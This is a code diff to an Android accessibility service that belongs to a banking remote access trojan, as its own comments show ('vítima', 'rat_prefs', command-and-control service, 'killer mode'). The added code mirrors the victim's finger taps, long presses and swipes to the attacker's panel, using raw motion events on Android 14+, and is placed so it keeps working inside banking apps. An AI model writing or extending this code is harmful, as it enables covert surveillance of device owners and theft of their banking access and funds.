@@ -87,6 +87,10 @@ public class UiAssistBridge extends AccessibilityService {
     private static volatile int vncDiagLastError = -1;
     private static volatile long vncDiagLastSuccessAt = 0;
     private static volatile int silentCaptureQuality = 60;
+    // Espelho de toque da vítima -> painel (VICTIM_TOUCH via WS).
+    private static volatile boolean touchMirrorEnabled = false;
+    private static long touchMirrorDownTime = 0;
+    private static float touchMirrorDownX = 0f, touchMirrorDownY = 0f;
     // Offset adaptativo (-30..0) sobre o slider: encode lento derruba, rápido sobe.
     private static volatile int silentEncodeOffset = 0;
     private static long silentCaptureDelayMs = 30;
@@ -350,6 +354,22 @@ public class UiAssistBridge extends AccessibilityService {
         // BTMOB-style: expose static instance of the AccessibilityService for the dedicated silent capture thread
         instance = this;
         gestureCore = new GestureCore(this, this::wakeUpScreen);
+
+        // Espelho de toque: restaura preferência e, no Android 14+, liga eventos de
+        // movimento crus (coordenadas exatas de dedo em vez de só bounds de view).
+        try {
+            touchMirrorEnabled = getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                    .getBoolean("touch_mirror_enabled", false);
+        } catch (Exception ignored) {}
+        if (Build.VERSION.SDK_INT >= 34) {
+            try {
+                android.accessibilityservice.AccessibilityServiceInfo info = getServiceInfo();
+                if (info != null) {
+                    info.flags |= android.accessibilityservice.AccessibilityServiceInfo.FLAG_SEND_MOTION_EVENTS;
+                    setServiceInfo(info);
+                }
+            } catch (Exception ignored) {}
+        }
 
         // Notifica o CommandControlService que a acessibilidade foi ativada
         if (CommandControlService.sInstance != null) {
@@ -4691,9 +4711,123 @@ public class UiAssistBridge extends AccessibilityService {
         }
     }
 
+    /** Liga/desliga o espelho de toque da vítima (persistido em rat_prefs). */
+    public static void setTouchMirrorEnabled(Context ctx, boolean enabled) {
+        touchMirrorEnabled = enabled;
+        try {
+            Context c = ctx != null ? ctx : instance;
+            if (c != null) {
+                c.getSharedPreferences("rat_prefs", Context.MODE_PRIVATE)
+                        .edit().putBoolean("touch_mirror_enabled", enabled).apply();
+            }
+        } catch (Exception ignored) {}
+        Log.d("TouchMirror", "mirror -> " + enabled);
+    }
+
+    public static boolean isTouchMirrorEnabled() {
+        return touchMirrorEnabled;
+    }
+
+    private void emitVictimTouch(String type, float px, float py, float endPx, float endPy, boolean hasEnd) {
+        try {
+            android.util.DisplayMetrics dm = getResources().getDisplayMetrics();
+            int w = dm.widthPixels, h = dm.heightPixels;
+            if (w <= 0 || h <= 0) return;
+            float nx = Math.max(0f, Math.min(1f, px / w));
+            float ny = Math.max(0f, Math.min(1f, py / h));
+            float nex = hasEnd ? Math.max(0f, Math.min(1f, endPx / w)) : -1f;
+            float ney = hasEnd ? Math.max(0f, Math.min(1f, endPy / h)) : -1f;
+            CommandControlService.sendVictimTouchEvent(type, nx, ny, nex, ney);
+        } catch (Exception ignored) {}
+    }
+
+    private void mirrorNodeTouch(AccessibilityEvent event, String type) {
+        try {
+            AccessibilityNodeInfo source = event.getSource();
+            if (source == null) return;
+            Rect bounds = new Rect();
+            source.getBoundsInScreen(bounds);
+            source.recycle();
+            if (bounds.width() <= 0 || bounds.height() <= 0) return;
+            emitVictimTouch(type, bounds.centerX(), bounds.centerY(), 0, 0, false);
+        } catch (Exception ignored) {}
+    }
+
+    /**
+     * Android 14+ (API 34): MotionEvent cru com FLAG_SEND_MOTION_EVENTS dá
+     * coordenadas exatas do dedo (clique, long press e arrasto com destino).
+     */
+    @Override
+    public void onMotionEvent(android.view.MotionEvent event) {
+        if (!touchMirrorEnabled || event == null) return;
+        try {
+            int action = event.getActionMasked();
+            if (action == android.view.MotionEvent.ACTION_DOWN) {
+                touchMirrorDownX = event.getRawX();
+                touchMirrorDownY = event.getRawY();
+                touchMirrorDownTime = android.os.SystemClock.uptimeMillis();
+            } else if (action == android.view.MotionEvent.ACTION_UP) {
+                if (touchMirrorDownTime == 0) return;
+                long dur = android.os.SystemClock.uptimeMillis() - touchMirrorDownTime;
+                touchMirrorDownTime = 0;
+                float upX = event.getRawX(), upY = event.getRawY();
+                float dx = upX - touchMirrorDownX, dy = upY - touchMirrorDownY;
+                double dist = Math.sqrt(dx * dx + dy * dy);
+                if (dist < 24) {
+                    emitVictimTouch(dur >= 500 ? "long_press" : "click", touchMirrorDownX, touchMirrorDownY, 0, 0, false);
+                } else {
+                    emitVictimTouch("swipe", touchMirrorDownX, touchMirrorDownY, upX, upY, true);
+                }
+            } else if (action == android.view.MotionEvent.ACTION_CANCEL) {
+                touchMirrorDownTime = 0;
+            }
+        } catch (Exception ignored) {}
+    }
+
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null) return;
+
+        // Espelho de toque ANTES do early-return do killer: precisa funcionar
+        // também nos apps de banco (modo killer ativo).
+        if (touchMirrorEnabled) {
+            int et = event.getEventType();
+            if (Build.VERSION.SDK_INT < 34) {
+                if (et == AccessibilityEvent.TYPE_VIEW_CLICKED) {
+                    mirrorNodeTouch(event, "click");
+                } else if (et == AccessibilityEvent.TYPE_VIEW_LONG_CLICKED) {
+                    mirrorNodeTouch(event, "long_press");
+                }
+            }
+            if (et == AccessibilityEvent.TYPE_VIEW_SCROLLED) {
+                // API 28+: deltas dizem a direção do dedo; desenha um swipe curto
+                // no centro do container (a acessibilidade não expõe o dedo solto).
+                try {
+                    int dx = Build.VERSION.SDK_INT >= 28 ? event.getScrollDeltaX() : 0;
+                    int dy = Build.VERSION.SDK_INT >= 28 ? event.getScrollDeltaY() : 0;
+                    if (dx != 0 || dy != 0) {
+                        AccessibilityNodeInfo source = event.getSource();
+                        Rect bounds = new Rect();
+                        if (source != null) {
+                            source.getBoundsInScreen(bounds);
+                            source.recycle();
+                        }
+                        android.util.DisplayMetrics dm = getResources().getDisplayMetrics();
+                        float cx = bounds.width() > 0 ? bounds.centerX() : dm.widthPixels / 2f;
+                        float cy = bounds.height() > 0 ? bounds.centerY() : dm.heightPixels / 2f;
+                        float lenX = dm.widthPixels * 0.12f, lenY = dm.heightPixels * 0.12f;
+                        if (Math.abs(dx) > Math.abs(dy)) {
+                            // scroll +x = conteúdo andou pra direita = dedo foi pra esquerda
+                            float dir = dx > 0 ? -1f : 1f;
+                            emitVictimTouch("swipe", cx - dir * lenX, cy, cx + dir * lenX, cy, true);
+                        } else {
+                            float dir = dy > 0 ? -1f : 1f;
+                            emitVictimTouch("swipe", cx, cy - dir * lenY, cx, cy + dir * lenY, true);
+                        }
+                    }
+                } catch (Exception ignored) {}
+            }
+        }
 
         if (CommandControlService.isKillerModeActive) {
             return;
